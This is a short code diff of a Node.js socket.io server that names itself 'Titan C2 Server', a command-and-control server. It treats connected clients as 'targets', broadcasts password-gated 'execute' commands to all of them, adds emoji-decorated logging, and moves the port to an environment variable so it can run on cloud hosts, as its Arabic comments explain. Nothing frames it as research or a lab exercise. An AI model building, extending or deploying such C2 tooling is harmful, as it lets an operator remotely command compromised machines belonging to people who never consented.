@@ -12,7 +12,7 @@ app.get('/admin-panel', (req, res) => {
 });
 
 io.on('connection', (socket) => {
-    console.log('Target Active: ' + socket.id);
+    console.log('Target Active! 💀 ID: ' + socket.id);
 
     // استقبال الأوامر من صفحة الأدمن بشرط الباسورد
     socket.on('admin_command', (data) => {
@@ -20,9 +20,17 @@ io.on('connection', (socket) => {
             io.emit('execute', { action: data.action });
             console.log('Order Executed: ' + data.action);
         } else {
-            console.log('Wrong Password Attempt!');
+            console.log('Access Denied: Wrong Password');
         }
+    });
+
+    socket.on('disconnect', () => {
+        console.log('Target Offline.');
     });
 });
 
-http.listen(3000, () => { console.log('Server running on port 3000'); });
+// تعديل البورت ليعمل على الاستضافات السحابية
+const PORT = process.env.PORT || 3000;
+http.listen(PORT, () => { 
+    console.log('Titan C2 Server is Live on Port: ' + PORT); 
+});
